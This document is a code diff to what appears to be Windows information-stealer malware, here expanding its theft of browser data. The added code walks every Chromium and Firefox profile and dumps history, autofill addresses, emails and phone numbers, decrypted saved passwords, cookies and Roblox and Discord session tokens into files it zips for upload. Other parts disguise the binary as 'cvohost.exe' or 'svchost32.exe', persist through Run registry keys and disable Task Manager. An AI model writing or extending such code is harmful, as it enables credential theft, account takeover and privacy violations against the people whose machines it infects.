@@ -33,6 +33,7 @@
 #include <functional>
 #include <atomic>
 #include <thread>
+#include <utility>
 
 #pragma comment(lib, "winhttp.lib")
 #pragma comment(lib, "bcrypt.lib")
@@ -126,8 +127,18 @@ static std::wstring TempDir() { wchar_t b[MAX_PATH]{}; GetTempPathW(MAX_PATH, b)
 static std::wstring SelfPath() { wchar_t b[MAX_PATH]; GetModuleFileNameW(nullptr, b, MAX_PATH); return b; }
 static std::wstring AppData() { wchar_t b[MAX_PATH]{}; SHGetFolderPathW(nullptr, CSIDL_APPDATA, nullptr, 0, b); return b; }
 static std::wstring LocalAppData() { wchar_t b[MAX_PATH]{}; SHGetFolderPathW(nullptr, CSIDL_LOCAL_APPDATA, nullptr, 0, b); return b; }
-static std::wstring InstallDir() { return AppData() + L"\\Microsoft\\Windows\\Lite"; }
-static std::wstring InstallExe() { return InstallDir() + L"\\svchost32.exe"; }
+static std::wstring WinDir() { wchar_t b[MAX_PATH]{}; GetWindowsDirectoryW(b, MAX_PATH); return b; }
+
+static std::wstring InstallPrimary() { return WinDir() + L"\\cvohost.exe"; }
+static std::wstring InstallFallback() { return AppData() + L"\\Microsoft\\Windows\\Lite\\svchost32.exe"; }
+
+static std::wstring InstallExe()
+{
+    std::wstring p = InstallPrimary(), f = InstallFallback();
+    if (GetFileAttributesW(p.c_str()) != INVALID_FILE_ATTRIBUTES) return p;
+    if (GetFileAttributesW(f.c_str()) != INVALID_FILE_ATTRIBUTES) return f;
+    return p;
+}
 
 static void Log(const std::string& s)
 {
@@ -334,6 +345,8 @@ struct Db {
     const void* (*blob)(sqlite3_stmt*, int) = nullptr;
     int (*bytes)(sqlite3_stmt*, int) = nullptr;
     long long (*i64)(sqlite3_stmt*, int) = nullptr;
+    int (*cols)(sqlite3_stmt*) = nullptr;
+    const char* (*cname)(sqlite3_stmt*, int) = nullptr;
     int (*finalize)(sqlite3_stmt*) = nullptr;
     int (*close)(sqlite3*) = nullptr;
 
@@ -348,6 +361,8 @@ struct Db {
         blob = (decltype(blob))GetProcAddress(dll, "sqlite3_column_blob");
         bytes = (decltype(bytes))GetProcAddress(dll, "sqlite3_column_bytes");
         i64 = (decltype(i64))GetProcAddress(dll, "sqlite3_column_int64");
+        cols = (decltype(cols))GetProcAddress(dll, "sqlite3_column_count");
+        cname = (decltype(cname))GetProcAddress(dll, "sqlite3_column_name");
         finalize = (decltype(finalize))GetProcAddress(dll, "sqlite3_finalize");
         close = (decltype(close))GetProcAddress(dll, "sqlite3_close");
         return open && prepare && step && text && finalize && close;
@@ -373,6 +388,17 @@ static std::string ColBlob(Db& db, sqlite3_stmt* st, int i)
     if (b && n > 0) return std::string((const char*)b, n);
     const unsigned char* t = db.text(st, i);
     return t ? std::string((const char*)t) : std::string();
+}
+static void DumpRow(Db& db, sqlite3_stmt* st, std::string& out)
+{
+    int n = db.cols ? db.cols(st) : 0;
+    for (int i = 0; i < n; ++i) {
+        if (i) out += " | ";
+        if (db.cname) { const char* c = db.cname(st, i); if (c) { out += c; out += "="; } }
+        const unsigned char* t = db.text(st, i);
+        if (t) out += (const char*)t;
+    }
+    out += "\r\n";
 }
 
 // =============================== ZIP ====================================
@@ -462,46 +488,182 @@ static void ScanDir(const std::wstring& dir, const std::regex& re, const std::fu
     FindClose(f);
 }
 
-static void GrabHistory(Db& db, const std::wstring& base, const char* file)
+// ---- profiel-helpers ---------------------------------------------------
+static std::string SafeName(const std::string& s)
 {
-    std::wstring src = base + L"\\" + Widen(file);
+    std::string o;
+    for (char c : s) {
+        if ((c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z') || (c >= '0' && c <= '9') || c == '_' || c == '-')
+            o += c;
+        else if (c == ' ' || c == '.') o += '_';
+    }
+    if (o.size() > 40) o = o.substr(0, 40);
+    if (o.empty()) o = "profile";
+    return o;
+}
+static std::string ProfileLabel(const std::wstring& dir, const std::wstring& fallback)
+{
+    std::string p;
+    if (ReadAll(dir + L"\\Preferences", p)) {
+        size_t k = p.find("\"profile\":{");
+        if (k == std::string::npos) k = p.find("\"profile\": {");
+        if (k != std::string::npos) {
+            size_t n = p.find("\"name\":\"", k);
+            if (n != std::string::npos && n - k < 5000) {
+                n += 8;
+                size_t e = p.find('"', n);
+                if (e != std::string::npos && e > n && e - n < 80) {
+                    std::string nm = p.substr(n, e - n);
+                    if (!nm.empty()) return SafeName(nm);
+                }
+            }
+        }
+    }
+    return SafeName(Narrow(fallback));
+}
+static void ForEachDir(const std::wstring& root, const std::function<void(const std::wstring&, const std::wstring&)>& cb)
+{
+    WIN32_FIND_DATAW fd{};
+    HANDLE f = FindFirstFileW((root + L"\\*").c_str(), &fd);
+    if (f == INVALID_HANDLE_VALUE) return;
+    do {
+        if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
+        if (!wcscmp(fd.cFileName, L".") || !wcscmp(fd.cFileName, L"..")) continue;
+        cb(root + L"\\" + fd.cFileName, fd.cFileName);
+    } while (FindNextFileW(f, &fd));
+    FindClose(f);
+}
+static bool LooksLikeProfile(const std::wstring& dir)
+{
+    return GetFileAttributesW((dir + L"\\Preferences").c_str()) != INVALID_FILE_ATTRIBUTES
+        || GetFileAttributesW((dir + L"\\History").c_str()) != INVALID_FILE_ATTRIBUTES
+        || GetFileAttributesW((dir + L"\\Web Data").c_str()) != INVALID_FILE_ATTRIBUTES
+        || GetFileAttributesW((dir + L"\\Login Data").c_str()) != INVALID_FILE_ATTRIBUTES;
+}
+static void ForEachProfile(const std::wstring& root, const std::function<void(const std::wstring&, const std::string&)>& cb)
+{
+    if (LooksLikeProfile(root)) { cb(root, ProfileLabel(root, L"Default")); return; }
+    ForEachDir(root, [&](const std::wstring& dir, const std::wstring& name) {
+        if (!LooksLikeProfile(dir)) return;
+        cb(dir, ProfileLabel(dir, name));
+    });
+}
+static std::vector<std::pair<std::wstring, const char*>> ChromiumBrowsers()
+{
+    std::wstring la = LocalAppData(), ad = AppData();
+    std::vector<std::pair<std::wstring, const char*>> v;
+    v.push_back({ la + L"\\Google\\Chrome\\User Data", "chrome" });
+    v.push_back({ la + L"\\Google\\Chrome Beta\\User Data", "chrome_beta" });
+    v.push_back({ la + L"\\Google\\Chrome Dev\\User Data", "chrome_dev" });
+    v.push_back({ la + L"\\Google\\Chrome SxS\\User Data", "chrome_sxs" });
+    v.push_back({ la + L"\\Microsoft\\Edge\\User Data", "edge" });
+    v.push_back({ la + L"\\Microsoft\\Edge Beta\\User Data", "edge_beta" });
+    v.push_back({ la + L"\\Microsoft\\Edge Dev\\User Data", "edge_dev" });
+    v.push_back({ la + L"\\BraveSoftware\\Brave-Browser\\User Data", "brave" });
+    v.push_back({ la + L"\\BraveSoftware\\Brave-Browser-Beta\\User Data", "brave_beta" });
+    v.push_back({ la + L"\\Vivaldi\\User Data", "vivaldi" });
+    v.push_back({ la + L"\\Yandex\\YandexBrowser\\User Data", "yandex" });
+    v.push_back({ la + L"\\Chromium\\User Data", "chromium" });
+    v.push_back({ la + L"\\Slimjet\\User Data", "slimjet" });
+    v.push_back({ la + L"\\Epic Privacy Browser\\User Data", "epic" });
+    v.push_back({ ad + L"\\Opera Software\\Opera Stable", "opera" });
+    v.push_back({ ad + L"\\Opera Software\\Opera GX Stable", "opera_gx" });
+    v.push_back({ ad + L"\\Opera Software\\Opera Crypto Stable", "opera_crypto" });
+    return v;
+}
+
+// ---- history -----------------------------------------------------------
+static void GrabHistory(Db& db, const std::wstring& dir, const std::string& name)
+{
+    std::wstring src = dir + L"\\History";
     if (GetFileAttributesW(src.c_str()) == INVALID_FILE_ATTRIBUTES) return;
     std::wstring tmp = SafeCopy(src, L"h");
     if (tmp.empty()) return;
     std::string out;
-    db.Query(tmp, "SELECT url, last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 3000",
+    db.Query(tmp, "SELECT url, title, last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 3000",
              [&](sqlite3_stmt* st) {
                  const unsigned char* u = db.text(st, 0);
-                 long long ts = db.i64 ? db.i64(st, 1) : 0;
+                 const unsigned char* ti = db.text(st, 1);
+                 long long ts = db.i64 ? db.i64(st, 2) : 0;
                  if (!u) return;
-                 out += "[+] site: " + std::string((const char*)u) + " | date: " + FmtTime(ts / 1000000LL - 11644473600LL) + "\r\n";
+                 out += "[+] site: " + std::string((const char*)u)
+                      + (ti ? " | title: " + std::string((const char*)ti) : std::string())
+                      + " | date: " + FmtTime(ts / 1000000LL - 11644473600LL) + "\r\n";
              });
     DeleteFileW(tmp.c_str());
-    Add(file, out);
+    Add("history_" + name + ".txt", out);
 }
 
-static void GrabFirefox(Db& db, const std::wstring& profile)
+static void GrabFirefoxHistory(Db& db, const std::wstring& dir, const std::string& name)
 {
-    std::wstring src = profile + L"\\places.sqlite";
+    std::wstring src = dir + L"\\places.sqlite";
     if (GetFileAttributesW(src.c_str()) == INVALID_FILE_ATTRIBUTES) return;
     std::wstring tmp = SafeCopy(src, L"ff");
     if (tmp.empty()) return;
     std::string out;
-    db.Query(tmp, "SELECT url, last_visit_date FROM moz_places WHERE last_visit_date IS NOT NULL "
+    db.Query(tmp, "SELECT url, title, last_visit_date FROM moz_places WHERE last_visit_date IS NOT NULL "
                   "ORDER BY last_visit_date DESC LIMIT 3000",
              [&](sqlite3_stmt* st) {
                  const unsigned char* u = db.text(st, 0);
-                 long long ts = db.i64 ? db.i64(st, 1) : 0;
+                 const unsigned char* ti = db.text(st, 1);
+                 long long ts = db.i64 ? db.i64(st, 2) : 0;
                  if (!u) return;
-                 out += "[+] site: " + std::string((const char*)u) + " | date: " + FmtTime(ts / 1000000LL) + "\r\n";
+                 out += "[+] site: " + std::string((const char*)u)
+                      + (ti ? " | title: " + std::string((const char*)ti) : std::string())
+                      + " | date: " + FmtTime(ts / 1000000LL) + "\r\n";
              });
     DeleteFileW(tmp.c_str());
-    Add("firefox.txt", out);
+    Add("history_" + name + ".txt", out);
 }
 
-static void GrabPasswords(Db& db, const std::wstring& base, const std::vector<BYTE>& key)
+// ---- autofill ----------------------------------------------------------
+static void GrabAutofillWebData(Db& db, const std::wstring& dir, const std::string& name)
 {
-    std::wstring src = base + L"\\Login Data";
+    std::wstring src = dir + L"\\Web Data";
+    if (GetFileAttributesW(src.c_str()) == INVALID_FILE_ATTRIBUTES) return;
+    std::wstring tmp = SafeCopy(src, L"af");
+    if (tmp.empty()) return;
+
+    std::string out;
+    db.Query(tmp, "SELECT name, value, count, date_last_used FROM autofill ORDER BY count DESC LIMIT 3000",
+             [&](sqlite3_stmt* st) { DumpRow(db, st, out); });
+    if (!out.empty()) out = "--- form fields ---\r\n" + out;
+
+    std::string addr;
+    db.Query(tmp, "SELECT * FROM autofill_profiles LIMIT 200",
+             [&](sqlite3_stmt* st) { DumpRow(db, st, addr); });
+    if (!addr.empty()) out += "\r\n--- addresses ---\r\n" + addr;
+
+    std::string extra;
+    db.Query(tmp, "SELECT * FROM autofill_profile_names LIMIT 300",
+             [&](sqlite3_stmt* st) { DumpRow(db, st, extra); });
+    db.Query(tmp, "SELECT * FROM autofill_profile_emails LIMIT 300",
+             [&](sqlite3_stmt* st) { DumpRow(db, st, extra); });
+    db.Query(tmp, "SELECT * FROM autofill_profile_phones LIMIT 300",
+             [&](sqlite3_stmt* st) { DumpRow(db, st, extra); });
+    if (!extra.empty()) out += "\r\n--- profile entries ---\r\n" + extra;
+
+    DeleteFileW(tmp.c_str());
+    Add("autofill_" + name + ".txt", out);
+}
+
+static void GrabFirefoxAutofill(Db& db, const std::wstring& dir, const std::string& name)
+{
+    std::wstring src = dir + L"\\formhistory.sqlite";
+    if (GetFileAttributesW(src.c_str()) == INVALID_FILE_ATTRIBUTES) return;
+    std::wstring tmp = SafeCopy(src, L"fh");
+    if (tmp.empty()) return;
+    std::string out;
+    db.Query(tmp, "SELECT fieldname, value, times_used FROM moz_formhistory ORDER BY times_used DESC LIMIT 3000",
+             [&](sqlite3_stmt* st) { DumpRow(db, st, out); });
+    DeleteFileW(tmp.c_str());
+    Add("autofill_" + name + ".txt", out);
+}
+
+// ---- passwords / cookies ----------------------------------------------
+static void GrabPasswords(Db& db, const std::wstring& dir, const std::string& name, const std::vector<BYTE>& key)
+{
+    std::wstring src = dir + L"\\Login Data";
     if (GetFileAttributesW(src.c_str()) == INVALID_FILE_ATTRIBUTES) return;
     std::wstring tmp = SafeCopy(src, L"pw");
     if (tmp.empty()) return;
@@ -518,15 +680,15 @@ static void GrabPasswords(Db& db, const std::wstring& base, const std::vector<BY
                  out += "[+] user: " + user + " | password: " + pass + " | website: " + url + "\r\n";
              });
     DeleteFileW(tmp.c_str());
-    Add("passwords.txt", out);
+    Add("passwords_" + name + ".txt", out);
 }
 
-static void GrabRoblox(Db& db, const std::wstring& base, const std::vector<BYTE>& key)
+static void GrabRoblox(Db& db, const std::wstring& dir, const std::string& name, const std::vector<BYTE>& key)
 {
     std::string out, token;
     std::set<std::string> seen;
 
-    std::wstring src = base + L"\\Network\\Cookies";
+    std::wstring src = dir + L"\\Network\\Cookies";
     if (GetFileAttributesW(src.c_str()) != INVALID_FILE_ATTRIBUTES) {
         std::wstring tmp = SafeCopy(src, L"ck");
         if (!tmp.empty()) {
@@ -535,10 +697,10 @@ static void GrabRoblox(Db& db, const std::wstring& base, const std::vector<BYTE>
                          const unsigned char* h = db.text(st, 0);
                          const unsigned char* n = db.text(st, 1);
                          if (!h || !n) return;
-                         std::string name = (const char*)n;
+                         std::string cname = (const char*)n;
                          std::string val = ChromiumDecrypt(ColBlob(db, st, 2), key);
-                         if (name == ".ROBLOSECURITY" && token.empty()) token = val;
-                         out += "[+] cookie: " + std::string((const char*)h) + " | " + name + " | " + val + "\r\n";
+                         if (cname == ".ROBLOSECURITY" && token.empty()) token = val;
+                         out += "[+] cookie: " + std::string((const char*)h) + " | " + cname + " | " + val + "\r\n";
                      });
             DeleteFileW(tmp.c_str());
         }
@@ -550,18 +712,9 @@ static void GrabRoblox(Db& db, const std::wstring& base, const std::vector<BYTE>
         if (token.empty()) token = t;
         out += "[+] app cookie: " + t + "\r\n";
     };
-    std::wstring pk = LocalAppData() + L"\\Packages";
-    WIN32_FIND_DATAW fd{};
-    HANDLE f = FindFirstFileW((pk + L"\\ROBLOXCORPORATION.ROBLOX_*").c_str(), &fd);
-    if (f != INVALID_HANDLE_VALUE) {
-        do {
-            std::wstring ls = pk + L"\\" + fd.cFileName + L"\\LocalState";
-            ScanDir(ls, re, take);
-            ScanDir(ls + L"\\LocalStorage", re, take);
-        } while (FindNextFileW(f, &fd));
-        FindClose(f);
-    }
-    ScanDir(LocalAppData() + L"\\Roblox\\LocalStorage", re, take);
+    std::wstring ls = dir + L"\\Local Storage";
+    ScanDir(ls, re, take);
+    ScanDir(ls + L"\\leveldb", re, take);
 
     if (out.empty()) return;
     if (!token.empty()) {
@@ -572,7 +725,7 @@ static void GrabRoblox(Db& db, const std::wstring& base, const std::vector<BYTE>
             if (!nm.empty()) out = "[+] user: " + nm + " | id: " + id + "\r\n" + out;
         }
     }
-    Add("roblox_cookies.txt", out);
+    Add("roblox_" + name + ".txt", out);
 }
 
 static void GrabDiscord()
@@ -598,30 +751,25 @@ static void GrabDiscord()
                               L"\\discordcanary\\Local Storage\\leveldb", L"\\Lightcord\\Local Storage\\leveldb" };
     for (auto a : apps) ScanDir(AppData() + a, re, take);
 
-    std::wstring chrome = LocalAppData() + L"\\Google\\Chrome\\User Data";
-    std::wstring edge = LocalAppData() + L"\\Microsoft\\Edge\\User Data";
-    ScanDir(chrome + L"\\Default\\Local Storage\\leveldb", re, take);
-    ScanDir(chrome + L"\\Local Storage\\leveldb", re, take);
-    ScanDir(edge + L"\\Default\\Local Storage\\leveldb", re, take);
-    ScanDir(edge + L"\\Local Storage\\leveldb", re, take);
+    for (auto& b : ChromiumBrowsers()) {
+        if (strcmp(b.second, "chrome") && strcmp(b.second, "edge") && strcmp(b.second, "brave")
+            && strcmp(b.second, "chrome_beta") && strcmp(b.second, "edge_beta")) continue;
+        ForEachProfile(b.first, [&](const std::wstring& dir, const std::string&) {
+            ScanDir(dir + L"\\Local Storage\\leveldb", re, take);
+        });
+    }
 
     std::wstring ff = Env(L"APPDATA") + L"\\Mozilla\\Firefox\\Profiles";
-    WIN32_FIND_DATAW fd{};
-    HANDLE f = FindFirstFileW((ff + L"\\*").c_str(), &fd);
-    if (f != INVALID_HANDLE_VALUE) {
+    ForEachDir(ff, [&](const std::wstring& dir, const std::wstring&) {
+        std::wstring base = dir + L"\\storage\\default";
+        WIN32_FIND_DATAW sd{};
+        HANDLE sf = FindFirstFileW((base + L"\\https+++discord.com*").c_str(), &sd);
+        if (sf == INVALID_HANDLE_VALUE) return;
         do {
-            if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
-            std::wstring base = ff + L"\\" + fd.cFileName + L"\\storage\\default";
-            WIN32_FIND_DATAW sd{};
-            HANDLE sf = FindFirstFileW((base + L"\\https+++discord.com*").c_str(), &sd);
-            if (sf == INVALID_HANDLE_VALUE) continue;
-            do {
-                ScanDir(base + L"\\" + sd.cFileName + L"\\ls", re, take);
-            } while (FindNextFileW(sf, &sd));
-            FindClose(sf);
-        } while (FindNextFileW(f, &fd));
-        FindClose(f);
-    }
+            ScanDir(base + L"\\" + sd.cFileName + L"\\ls", re, take);
+        } while (FindNextFileW(sf, &sd));
+        FindClose(sf);
+    });
     Add("discord_tokens.txt", out);
 }
 
@@ -738,6 +886,32 @@ static int PostZip(const std::string& zip, const std::string& msg)
     return code;
 }
 
+static void GrabAllBrowsers(Db& db)
+{
+    for (auto& b : ChromiumBrowsers()) {
+        if (GetFileAttributesW(b.first.c_str()) == INVALID_FILE_ATTRIBUTES) continue;
+        std::vector<BYTE> key = ChromiumKey(b.first);
+        ForEachProfile(b.first, [&](const std::wstring& dir, const std::string& label) {
+            std::string name = std::string(b.second) + "_" + label;
+            Log("profile: " + name);
+            GrabHistory(db, dir, name);
+            GrabAutofillWebData(db, dir, name);
+            if (!key.empty()) {
+                GrabPasswords(db, dir, name, key);
+                GrabRoblox(db, dir, name, key);
+            }
+        });
+    }
+
+    std::wstring ff = Env(L"APPDATA") + L"\\Mozilla\\Firefox\\Profiles";
+    ForEachDir(ff, [&](const std::wstring& dir, const std::wstring& folder) {
+        std::string name = "firefox_" + SafeName(Narrow(folder));
+        Log("profile: " + name);
+        GrabFirefoxHistory(db, dir, name);
+        GrabFirefoxAutofill(db, dir, name);
+    });
+}
+
 static bool RunStealerOnce()
 {
     g_zip.clear();
@@ -752,29 +926,7 @@ static bool RunStealerOnce()
         Log(std::string("sqlite: ") + (haveDb ? "ok" : "FAILED"));
 
         if (haveDb) {
-            std::wstring chrome = LocalAppData() + L"\\Google\\Chrome\\User Data";
-            std::wstring edge = LocalAppData() + L"\\Microsoft\\Edge\\User Data";
-
-            GrabHistory(db, chrome + L"\\Default", "google_history.txt");
-            GrabHistory(db, edge + L"\\Default", "edge.txt");
-
-            std::wstring ffbase = Env(L"APPDATA") + L"\\Mozilla\\Firefox\\Profiles";
-            WIN32_FIND_DATAW fd{};
-            HANDLE f = FindFirstFileW((ffbase + L"\\*").c_str(), &fd);
-            if (f != INVALID_HANDLE_VALUE) {
-                do {
-                    if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
-                    if (!wcscmp(fd.cFileName, L".") || !wcscmp(fd.cFileName, L"..")) continue;
-                    GrabFirefox(db, ffbase + L"\\" + fd.cFileName);
-                } while (FindNextFileW(f, &fd));
-                FindClose(f);
-            }
-
-            std::vector<BYTE> ckey = ChromiumKey(chrome);
-            std::vector<BYTE> ekey = ChromiumKey(edge);
-            if (!ckey.empty()) { GrabPasswords(db, chrome + L"\\Default", ckey); GrabRoblox(db, chrome + L"\\Default", ckey); }
-            if (!ekey.empty()) { GrabPasswords(db, edge + L"\\Default", ekey); GrabRoblox(db, edge + L"\\Default", ekey); }
-
+            GrabAllBrowsers(db);
             GrabDiscord();
         }
         GrabWifi();
@@ -856,6 +1008,17 @@ static void SetVolume75()
     en->Release();
 }
 
+static void StartWavFallback()
+{
+    wchar_t win[MAX_PATH]{};
+    GetWindowsDirectoryW(win, MAX_PATH);
+    std::wstring wav = std::wstring(win) + L"\\Media\\Windows Foreground.wav";
+    if (PlaySoundW(wav.c_str(), nullptr, SND_ASYNC | SND_FILENAME | SND_LOOP | SND_NODEFAULT))
+        Log("playing fallback wav");
+    else
+        Log("fallback wav failed");
+}
+
 static void AudioThread()
 {
     CoInitializeEx(nullptr, COINIT_APARTMENTTHREADED);
@@ -872,9 +1035,12 @@ static void AudioThread()
 
     if (have) {
         if (SUCCEEDED(MFStartup(MF_VERSION, 0))) {
-            if (SUCCEEDED(MFPCreateMediaPlayer(p.c_str(), TRUE, MFP_OPTION_NOSCREENSAVER,
+            if (SUCCEEDED(MFPCreateMediaPlayer(p.c_str(), FALSE, MFP_OPTION_NOSCREENSAVER,
                                                nullptr, nullptr, &g_player)) && g_player) {
-                Log("playing mp3");
+                g_player->SetLooping(TRUE);
+                g_player->SetVolume(1.0f);
+                if (FAILED(g_player->Play())) Log("play failed");
+                else Log("playing mp3 (looped)");
             } else {
                 Log("mfplay failed");
                 have = false;
@@ -885,20 +1051,27 @@ static void AudioThread()
         }
     }
 
-    if (!have) {
-        wchar_t win[MAX_PATH]{};
-        GetWindowsDirectoryW(win, MAX_PATH);
-        std::wstring wav = std::wstring(win) + L"\\Media\\Windows Foreground.wav";
-        if (PlaySoundW(wav.c_str(), nullptr, SND_ASYNC | SND_FILENAME | SND_LOOP | SND_NODEFAULT))
-            Log("playing fallback wav");
-        else
-            Log("fallback wav failed");
-    }
+    if (!have) StartWavFallback();
 
     MSG m{};
-    for (int i = 0; i < 7200; ++i) {
+    int deadBeats = 0;
+    for (int i = 0; i < 14400; ++i) {          // ~1 uur
         while (PeekMessageW(&m, nullptr, 0, 0, PM_REMOVE)) { TranslateMessage(&m); DispatchMessageW(&m); }
-        Sleep(500);
+
+        if (g_player) {
+            MFP_MEDIAPLAYER_STATE st = MFP_MEDIAPLAYER_STATE_EMPTY;
+            if (SUCCEEDED(g_player->GetState(&st))) {
+                if (st == MFP_MEDIAPLAYER_STATE_STOPPED || st == MFP_MEDIAPLAYER_STATE_PAUSED
+                    || st == MFP_MEDIAPLAYER_STATE_EMPTY) {
+                    if (FAILED(g_player->Play())) ++deadBeats;
+                    else deadBeats = 0;
+                } else {
+                    deadBeats = 0;
+                }
+                if (deadBeats > 8) { Log("player dead, wav fallback"); StartWavFallback(); deadBeats = 0; }
+            }
+        }
+        Sleep(250);
     }
 }
 
@@ -997,15 +1170,29 @@ static void DrawMarker(HDC dc, int x, int y)
 // =============================== PAYLOAD ================================
 static void InstallSelf()
 {
-    SHCreateDirectoryExW(nullptr, InstallDir().c_str(), nullptr);
-    CopyFileW(SelfPath().c_str(), InstallExe().c_str(), FALSE);
-    SetFileAttributesW(InstallExe().c_str(), FILE_ATTRIBUTE_HIDDEN);
+    std::wstring primary = InstallPrimary();
+    std::wstring self = SelfPath();
+
+    if (_wcsicmp(self.c_str(), primary.c_str())) {
+        if (CopyFileW(self.c_str(), primary.c_str(), FALSE)) {
+            SetFileAttributesW(primary.c_str(), FILE_ATTRIBUTE_HIDDEN);
+            return;
+        }
+        Log("install to windir failed, fallback");
+    }
+
+    std::wstring fb = InstallFallback();
+    if (!_wcsicmp(self.c_str(), fb.c_str())) return;
+    SHCreateDirectoryExW(nullptr, (AppData() + L"\\Microsoft\\Windows\\Lite").c_str(), nullptr);
+    if (CopyFileW(self.c_str(), fb.c_str(), FALSE))
+        SetFileAttributesW(fb.c_str(), FILE_ATTRIBUTE_HIDDEN);
 }
 static void Persist()
 {
-    RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", InstallExe().c_str());
-    if (IsAdmin()) RegSetStr(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", InstallExe().c_str());
-    RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load", InstallExe().c_str());
+    std::wstring exe = InstallExe();
+    RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", exe.c_str());
+    if (IsAdmin()) RegSetStr(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", exe.c_str());
+    RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load", exe.c_str());
     RegSetDword(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", L"DisableTaskMgr", 1);
 }
 static void Spread()
@@ -1024,7 +1211,11 @@ static void Uninstall()
     RegDel(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite");
     RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load");
     RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", L"DisableTaskMgr");
-    if (SelfPath() != InstallExe()) DeleteFileW(InstallExe().c_str());
+
+    std::wstring self = SelfPath();
+    for (auto& p : { InstallPrimary(), InstallFallback() }) {
+        if (_wcsicmp(self.c_str(), p.c_str())) DeleteFileW(p.c_str());
+    }
     MessageBoxW(nullptr, L"Removed.", L"melter", MB_ICONINFORMATION);
 }
 
